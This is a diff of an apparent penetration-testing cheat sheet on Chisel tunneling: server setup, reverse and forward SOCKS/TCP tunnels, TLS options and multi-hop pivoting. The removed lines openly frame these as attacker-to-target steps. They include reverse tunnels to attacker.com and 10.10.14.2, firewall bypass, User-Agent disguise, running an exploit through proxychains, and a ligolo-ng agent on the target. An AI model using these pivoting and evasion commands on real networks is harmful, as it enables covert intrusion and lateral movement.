@@ -37,29 +37,19 @@ Chisel carries TCP or UDP streams inside an HTTP transport secured with SSH. A n
 
 <details open>
 
-<summary>Server Setup (Attacker)</summary>
+<summary>Server Setup</summary>
 
-{% code title="Start reverse tunnel server on port 8080 (allows clients to push tunnels)" overflow="wrap" %}
+Run the server where reverse listeners should appear. Replace SERVER, USER:PASS and the printed FINGERPRINT. The saved SSH key keeps its fingerprint stable.
+
+{% code title="Generate a stable server SSH key" overflow="wrap" %}
 ```bash
-chisel server -p 8080 --reverse
+chisel server --keygen chisel-server.pem
 ```
 {% endcode %}
 
-{% code title="Server with TLS using Let&#x27;s Encrypt cert (port 443 for firewall bypass)" overflow="wrap" %}
+{% code title="Enable authenticated TCP, reverse and forward SOCKS tunnels" overflow="wrap" %}
 ```bash
-chisel server -p 443 --reverse --tls-domain attacker.com
-```
-{% endcode %}
-
-{% code title="Server with authentication" overflow="wrap" %}
-```bash
-chisel server -p 8080 --reverse --auth user:pass
-```
-{% endcode %}
-
-{% code title="Server with SOCKS5 support" overflow="wrap" %}
-```bash
-chisel server -p 8080 --reverse --socks5
+chisel server --keyfile chisel-server.pem -p 8080 --reverse --socks5 --auth USER:PASS
 ```
 {% endcode %}
 
@@ -67,41 +57,31 @@ chisel server -p 8080 --reverse --socks5
 
 <details open>
 
-<summary>Client Commands (Target)</summary>
+<summary>Client Tunnels</summary>
 
-{% code title="Reverse SOCKS5 proxy on attacker port 1080 (default)" overflow="wrap" %}
+Reverse destinations are reached by the client; normal forward destinations by the server. For reverse TCP, DESTINATION=127.0.0.1 means the client host itself. Use its port 5985 for WinRM, then connect to the operator loopback and chosen LOCAL_PORT. On Windows use the matching executable.
+
+{% code title="Reverse SOCKS: server loopback listener, client-side destinations" overflow="wrap" %}
 ```bash
-chisel client 10.10.14.2:8080 R:socks
+chisel client --auth USER:PASS --fingerprint FINGERPRINT http://SERVER:8080 R:127.0.0.1:1080:socks
 ```
 {% endcode %}
 
-{% code title="Reverse SOCKS5 proxy on attacker port 1080 (explicit)" overflow="wrap" %}
+{% code title="Reverse TCP: expose a service reached from the client" overflow="wrap" %}
 ```bash
-chisel client 10.10.14.2:8080 R:1080:socks
+chisel client --auth USER:PASS --fingerprint FINGERPRINT http://SERVER:8080 R:127.0.0.1:LOCAL_PORT:DESTINATION:DESTINATION_PORT
 ```
 {% endcode %}
 
-{% code title="Reverse port forward — expose internal RDP to attacker" overflow="wrap" %}
+{% code title="Forward TCP: client listener, server-side destination" overflow="wrap" %}
 ```bash
-chisel client 10.10.14.2:8080 R:3389:192.168.1.100:3389
+chisel client --auth USER:PASS --fingerprint FINGERPRINT http://SERVER:8080 127.0.0.1:LOCAL_PORT:DESTINATION:DESTINATION_PORT
 ```
 {% endcode %}
 
-{% code title="Expose target&#x27;s localhost:8080 on attacker as port 8888" overflow="wrap" %}
+{% code title="Forward SOCKS: proxy destinations are reached by the server" overflow="wrap" %}
 ```bash
-chisel client 10.10.14.2:8080 R:8888:127.0.0.1:8080
-```
-{% endcode %}
-
-{% code title="Forward tunnel — connect to internal host via attacker port 3000" overflow="wrap" %}
-```bash
-chisel client 10.10.14.2:8080 3000:192.168.1.100:3000
-```
-{% endcode %}
-
-{% code title="Client with authentication" overflow="wrap" %}
-```bash
-chisel client 10.10.14.2:8080 --auth user:pass R:socks
+chisel client --auth USER:PASS --fingerprint FINGERPRINT http://SERVER:8080 127.0.0.1:1080:socks
 ```
 {% endcode %}
 
@@ -109,35 +89,19 @@ chisel client 10.10.14.2:8080 --auth user:pass R:socks
 
 <details open>
 
-<summary>proxychains Configuration</summary>
+<summary>TLS &amp; Transport Options</summary>
 
-{% code title="Add chisel SOCKS5 proxy to proxychains config" overflow="wrap" %}
+The TLS certificate must match SERVER. For automatic certificates use server --tls-domain DOMAIN on port 443 with DNS/ACME reachability. --tls-skip-verify belongs to the client and is only a lab-certificate fallback. Optional client flags: --keepalive 25s, --header "User-Agent: Mozilla/5.0" and --proxy http://PROXY:PORT. Choosing port 80/443 alone does not enable TLS or guarantee firewall access.
+
+{% code title="Server HTTPS with an existing certificate and key" overflow="wrap" %}
 ```bash
-echo "socks5 127.0.0.1 1080" >> /etc/proxychains4.conf
+chisel server --keyfile chisel-server.pem -p 443 --reverse --auth USER:PASS --tls-cert server.crt --tls-key server.key
 ```
 {% endcode %}
 
-{% code title="Nmap through chisel tunnel via proxychains (TCP only)" overflow="wrap" %}
-```text
-proxychains nmap -sT -Pn 192.168.1.0/24
-```
-{% endcode %}
-
-{% code title="curl through tunnel" overflow="wrap" %}
-```text
-proxychains curl http://192.168.1.100/
-```
-{% endcode %}
-
-{% code title="Run exploit through tunnel" overflow="wrap" %}
-```text
-proxychains python3 exploit.py
-```
-{% endcode %}
-
-{% code title="SSH to internal host through tunnel" overflow="wrap" %}
-```text
-proxychains ssh user@192.168.1.100
+{% code title="Client HTTPS using a private certificate authority" overflow="wrap" %}
+```bash
+chisel client --auth USER:PASS --fingerprint FINGERPRINT --tls-ca ca.pem https://SERVER:443 R:127.0.0.1:1080:socks
 ```
 {% endcode %}
 
@@ -147,79 +111,20 @@ proxychains ssh user@192.168.1.100
 
 <summary>Multi-Hop Pivoting</summary>
 
-{% code title="Hop 1: Create SOCKS tunnel from Target1 to Attacker" overflow="wrap" %}
+Reuse the operator server from Server Setup. Run the first command on PIVOT1 and the second on PIVOT2. PIVOT2 must reach PIVOT1:8081; this relays its transport to the operator server. The operator receives separate SOCKS listeners on 1080 and 1081. Select each using a dedicated proxy configuration.
+
+{% code title="First pivot: SOCKS plus a transport relay for the next pivot" overflow="wrap" %}
 ```bash
-# Hop 1 (Attacker → Target1):
-chisel server -p 8080 --reverse  # attacker
-chisel client 10.10.14.2:8080 R:1080:socks  # target1
+chisel client --auth USER:PASS --fingerprint FINGERPRINT http://OPERATOR:8080 R:127.0.0.1:1080:socks 0.0.0.0:8081:127.0.0.1:8080
 ```
 {% endcode %}
 
-{% code title="Hop 2: Tunnel from Target2 through Target1 to Attacker (use different port 8081/1081)" overflow="wrap" %}
-```text
-# Hop 2 (Target1 → Target2 via Hop1):
-proxychains chisel client 10.10.14.2:8081 R:1081:socks  # run on target1 via socks
-```
-{% endcode %}
-
-{% code title="Reach second subnet through double pivot" overflow="wrap" %}
-```text
-proxychains4 -f /etc/proxychains4.conf nmap -sT 172.16.0.0/24
+{% code title="Second pivot: connect through the first pivot" overflow="wrap" %}
+```bash
+chisel client --auth USER:PASS --fingerprint FINGERPRINT http://PIVOT1:8081 R:127.0.0.1:1081:socks
 ```
 {% endcode %}
 
 </details>
 
-<details open>
-
-<summary>Firewall Bypass Techniques</summary>
-
-{% code title="Use port 443 — commonly allowed outbound through firewalls" overflow="wrap" %}
-```bash
-chisel server -p 443 --reverse
-```
-{% endcode %}
-
-{% code title="Use port 80 — HTTP traffic often allowed outbound" overflow="wrap" %}
-```bash
-chisel server -p 80 --reverse
-```
-{% endcode %}
-
-{% code title="Disguise traffic with browser User-Agent" overflow="wrap" %}
-```bash
-chisel client --header "User-Agent: Mozilla/5.0" attacker.com:443 R:socks
-```
-{% endcode %}
-
-{% code title="TLS without cert verification (testing only)" overflow="wrap" %}
-```bash
-chisel server -p 8080 --reverse --tls-skip-verify
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>Alternative: ligolo-ng</summary>
-
-{% code title="ligolo-ng proxy server (better than chisel for complex networks)" overflow="wrap" %}
-```bash
-./proxy -selfcert -laddr 0.0.0.0:11601  # attacker
-```
-{% endcode %}
-
-{% code title="ligolo-ng agent on target" overflow="wrap" %}
-```bash
-./agent -connect 10.10.14.2:11601 -ignore-cert  # target
-```
-{% endcode %}
-
-{% code title="Add route — full network access without proxychains" overflow="wrap" %}
-```bash
-ip route add 192.168.1.0/24 dev ligolo  # attacker
-```
-{% endcode %}
-
-</details>
+SOCKS client configuration and Ligolo-ng: [Pivoting & Port Forwarding](pivoting-port-forwarding.md). [Chisel documentation](https://github.com/jpillora/chisel).
